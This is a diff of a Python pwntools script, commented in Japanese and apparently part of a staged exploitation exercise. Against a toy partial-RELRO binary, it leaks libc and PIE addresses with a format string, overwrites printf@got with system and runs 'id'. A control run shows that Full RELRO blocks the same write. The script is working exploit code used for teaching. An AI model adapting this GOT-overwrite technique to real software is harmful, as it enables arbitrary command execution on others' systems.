@@ -1,9 +1,4 @@
-"""exploit_fmt_lazy.py の段階。"""
-from .common import *  # noqa: F401,F403
-
-from . import marker as stage_marker
-# -*- coding: utf-8 -*-
-"""部分 RELRO の GOT を書式文字列で書き換える（x64 / qemu 越し）。
+"""部分 RELRO の GOT を書式文字列で書き換える（x64 / qemu 越し・exploit_fmt_lazy.py の段階）。
 
 題材は `hello_fmt_lazy`（`hello_fmt.c` を `-Wl,-z,relro,-z,lazy` でビルドしただけ）。
 `hello_fmt` は Full RELRO なので GOT は起動時に読み取り専用になり、Lv5 はカナリアを
@@ -16,8 +11,7 @@ leak して戻り先を奪う経路しか無かった。Partial RELRO だと `pr
 x86_64 では可変長引数の 1〜5 番がレジスタ、6 番からスタック。この題材では
 `buf` の先頭がちょうど 6 番なので、`buf` のオフセット `off` は `6 + off/8` 番に対応する。
 
-    %39$p  カナリア（buf+264。今回は使わない）
-    %41$p  libc の戻り先（libc base + 0x2a601）
+    %41$p  libc の戻り先（libc_ret_offset(41) で実行時に較正）
     %45$p  main のアドレス（PIE base + main のオフセット）
 
 ## 書き込み
@@ -34,21 +28,20 @@ x86_64 では可変長引数の 1〜5 番がレジスタ、6 番からスタッ�
 成功の判定は、書き換え後の `printf("id")` が `system("id")` として走り、その出力に
 `uid=` が出ること。ペイロード自身の echo では判定しない。
 """
+from .common import *
+
+from . import marker as stage_marker
 
 
 
 
 
 BIN = "hello_fmt_lazy"
-CANARY_IDX = 39          # buf+264
-RET_IDX = 41             # buf+280
+RET_IDX = 41             # buf+280（戻り先は毎回実行時に libc_ret_offset() で較正する）
 MAIN_IDX = 45            # PIE + main
 BUF_IDX = 6              # buf+0
 # %41$ の値 - libc base。以前は 0x2A601 を定数で持っていたが、cross の libc 専用の値なので
 # 実行時に1回だけ較正する（CI のネイティブ x64 では別の値になる）。
-WS = set(b"\t\n\x0b\x0c\r ")
-
-
 PTR_OFF = 96                                   # ポインタ領域の先頭（8 バイト境界）
 
 
@@ -63,6 +56,30 @@ def make_payload(got, value):
     return fmtpayload.build_payload(value, addrs, first_index, ptr_offset=PTR_OFF)
 
 
+def _prepare_got_payload(bin_name: str, elf: ELF, libc: ELF, ret_off: int):
+    """対象プロセスから %41$p/%45$p を漏らし、`printf@got -> system` 書換用 (io, pie, libc_base, got, system, payload) を返す。"""
+    io = spawn(bin_name, no_aslr=False)
+    try:
+        io.sendline(f"%{RET_IDX}$p.%{MAIN_IDX}$p".encode())
+        line = io.recvline(timeout=5).decode(errors="replace").strip()
+        ret_v, main_v = (int(x, 16) for x in line.split("."))
+    except (ValueError, EOFError):
+        io.close()
+        return None
+    pie = main_v - elf.symbols["main"]
+    base = ret_v - ret_off
+    if pie & 0xFFF or base & 0xFFF or pie < 0x1000 or base < 0x1000:
+        io.close()
+        return None
+    got = pie + elf.got["printf"]
+    system = base + libc.symbols["system"]
+    payload = make_payload(got, system)
+    if len(payload) > 256 or any(b in WS for b in payload):
+        io.close()
+        return None
+    return io, pie, base, got, system, payload
+
+
 def control_full_relro(ret_off):
     """対照: Full RELRO 版（hello_fmt）に同じペイロードを撃つ。
 
@@ -73,26 +90,11 @@ def control_full_relro(ret_off):
     elf = ELF(binary("hello_fmt"), checksec=False)
     libc = ELF(LIBC_PATH, checksec=False)
 
-    for attempt in range(1, 11):
-        io = spawn("hello_fmt", no_aslr=False)
-        io.sendline(f"%{RET_IDX}$p.%{MAIN_IDX}$p".encode())
-        line = io.recvline(timeout=5).decode(errors="replace").strip()
-        try:
-            ret_v, main_v = (int(x, 16) for x in line.split("."))
-        except ValueError:
-            io.close()
+    for _attempt in range(1, 11):
+        prep = _prepare_got_payload("hello_fmt", elf, libc, ret_off)
+        if prep is None:
             continue
-        pie = main_v - elf.symbols["main"]
-        libc_base = ret_v - ret_off
-        if pie & 0xFFF or libc_base & 0xFFF or pie < 0x1000 or libc_base < 0x1000:
-            io.close()
-            continue
-
-        got = pie + elf.got["printf"]
-        payload = make_payload(got, libc_base + libc.symbols["system"])
-        if len(payload) > 256 or any(b in WS for b in payload):
-            io.close()
-            continue
+        io, _pie, _base, _got, _system, payload = prep
 
         # Full RELRO では %hn の書き込みで落ちるので、echo を待たずに EOF になるのが正常。
         # 例外をそのまま上げると「対照が失敗した」ではなく「スクリプトが落ちた」になる。
@@ -103,14 +105,14 @@ def control_full_relro(ret_off):
             io.sendline(b"id")
             io.shutdown("send")
             out = io.recvall(timeout=5).decode(errors="replace")
-            rc = io.poll()
         except (EOFError, BrokenPipeError):
-            rc = io.poll()
+            pass
         finally:
+            rc = io.poll(block=True)
             io.close()
 
-        blocked = "uid=" not in out
-        print(f"[対照] full RELRO に同じペイロード: rc={rc} シェル取得={'した' if not blocked else 'しない'}")
+        blocked = rc in (-11, -6) and "uid=" not in out
+        print(f"[対照] full RELRO に同じペイロード: rc={rc} シェル取得={'しない' if 'uid=' not in out else 'した'}")
         if blocked:
             print("CONTROL_FULL_RELRO_BLOCKS_WRITE")
             return True
@@ -119,54 +121,41 @@ def control_full_relro(ret_off):
 
 
 def main():
+    """部分 RELRO 版 `hello_fmt_lazy` の `printf@got` を書き換え、Full RELRO 対照も確認する。"""
     elf = ELF(binary(BIN), checksec=False)
     libc = ELF(LIBC_PATH, checksec=False)
     ret_off = libc_ret_offset(RET_IDX)
     if ret_off is None:
-        print("libc の戻り先オフセットを較正できなかった")
+        log.failure("libc の戻り先オフセットを較正できなかった")
         return 1
-    print(f"libc の戻り先オフセット = {ret_off:#x}（手元の libc で実測）")
+    log.info(f"libc の戻り先オフセット = {ret_off:#x}（手元の libc で実測）")
 
     for attempt in range(1, 31):
-        io = spawn(BIN, no_aslr=False)
-        io.sendline(f"%{RET_IDX}$p.%{MAIN_IDX}$p".encode())
-        line = io.recvline(timeout=5).decode(errors="replace").strip()
+        prep = _prepare_got_payload(BIN, elf, libc, ret_off)
+        if prep is None:
+            continue
+        io, pie, base, got, system, payload = prep
+
+        log.info(
+            f"pie={pie:#x} libc={base:#x} printf@got={got:#x} system={system:#x} "
+            f"(attempt {attempt}, payload={len(payload)}B)"
+        )
         try:
-            ret_v, main_v = (int(x, 16) for x in line.split("."))
-        except ValueError:
+            io.sendline(payload)              # ここで printf@got が system になる
+            io.recvline(timeout=5)            # 書き込み自体の echo（まだ printf）
+            io.sendline(b"id")                # 次の printf("id") は system("id")
+            io.shutdown("send")
+            text = io.recvall(timeout=5).decode(errors="replace")
+        finally:
             io.close()
-            continue
 
-        pie = main_v - elf.symbols["main"]
-        libc_base = ret_v - ret_off
-        if pie & 0xFFF or libc_base & 0xFFF or pie < 0x1000 or libc_base < 0x1000:
-            io.close()
-            continue
-
-        got = pie + elf.got["printf"]
-        system = libc_base + libc.symbols["system"]
-        payload = make_payload(got, system)
-        if len(payload) > 256 or any(b in WS for b in payload):
-            io.close()
-            continue                      # 空白バイトは scanf("%s") が切るのでやり直し
-
-        print(f"pie={pie:#x} libc={libc_base:#x} printf@got={got:#x} system={system:#x} "
-              f"(attempt {attempt}, payload={len(payload)}B)")
-        io.sendline(payload)              # ここで printf@got が system になる
-        io.recvline(timeout=5)            # 書き込み自体の echo（まだ printf）
-        io.sendline(b"id")                # 次の printf("id") は system("id")
-        io.shutdown("send")
-        out = io.recvall(timeout=5)
-        io.close()
-
-        text = out.decode(errors="replace")
         if "uid=" in text:
             print(stage_marker(15))
-            print(text.strip()[-300:])
+            print(text.strip()[-OUT_TAIL:])
             # 対照実験: 同じペイロードが Full RELRO 版では通らないことまで確かめる
             return 0 if control_full_relro(ret_off) else 1
-        print(f"失敗（attempt {attempt}）: {text.strip()[-200:]}")
-    print("失敗: 30 回とも条件が揃わなかった")
+        log.info(f"失敗（attempt {attempt}）: {text.strip()[-OUT_TAIL:]}")
+    log.failure("失敗: 30 回とも条件が揃わなかった")
     return 1
 
 
